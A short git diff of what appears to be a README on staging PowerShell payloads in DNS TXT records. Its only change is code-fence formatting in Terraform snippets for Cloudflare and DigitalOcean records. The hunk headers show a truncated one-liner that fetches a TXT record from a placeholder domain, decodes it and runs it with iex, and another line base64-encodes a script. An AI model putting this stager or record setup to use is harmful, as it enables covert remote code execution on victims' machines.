@@ -7,7 +7,8 @@ $m=(-join (resolve-dnsname -type txt txt.domain.here).strings); iex (([System.Te
 ```cat test.ps1 | base64 -w 0```
 
 # Terraform Config for Cloudflare
-```resource "cloudflare_record" "ninjatxt" {
+```
+resource "cloudflare_record" "ninjatxt" {
     domain = "crappydomain"
     name = "ms2"
     value = "[encodedjunkhere]"
@@ -16,7 +17,8 @@ $m=(-join (resolve-dnsname -type txt txt.domain.here).strings); iex (([System.Te
 }```
 
 # Digital Ocean Terraform
-```resource "digitalocean_domain" "arbitrarydomain" {
+```
+resource "digitalocean_domain" "arbitrarydomain" {
   name       = "arbitrary.domain"
   ip_address = "${digitalocean_droplet.arbitraryhost.ipv4_address}"
 }
